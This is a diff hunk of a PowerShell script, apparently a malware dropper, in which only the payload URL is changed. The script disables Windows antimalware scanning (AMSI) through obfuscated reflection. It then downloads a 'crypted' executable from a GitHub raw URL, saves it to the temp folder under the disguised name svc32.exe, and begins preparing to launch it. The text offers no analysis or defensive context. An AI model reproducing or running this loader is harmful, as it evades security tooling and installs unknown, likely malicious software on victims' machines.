@@ -1,7 +1,7 @@
 $t=[Ref].Assembly.GetType([string]::Join('',('Sy','stem','.','Man','age','ment','.','Auto','mat','ion','.','Am','si','Ut','ils')))
 $f=$t.GetField([string]::Join('',('am','si','Init','Fai','led')),[Reflection.BindingFlags]'NonPublic,Static')
 $f.SetValue($null,$true)
-$u='https://github.com/vfdd5612-creator/my/raw/refs/heads/main/powershell_crypted.exe'
+$u='https://github.com/vfdd5612-creator/my/raw/refs/heads/main/mileontrop_crypted.exe'
 $p="$env:TEMP\svc32.exe"
 [System.Net.WebClient]::new().DownloadFile($u,$p)
 $si=[System.Diagnostics.ProcessStartInfo]::new()
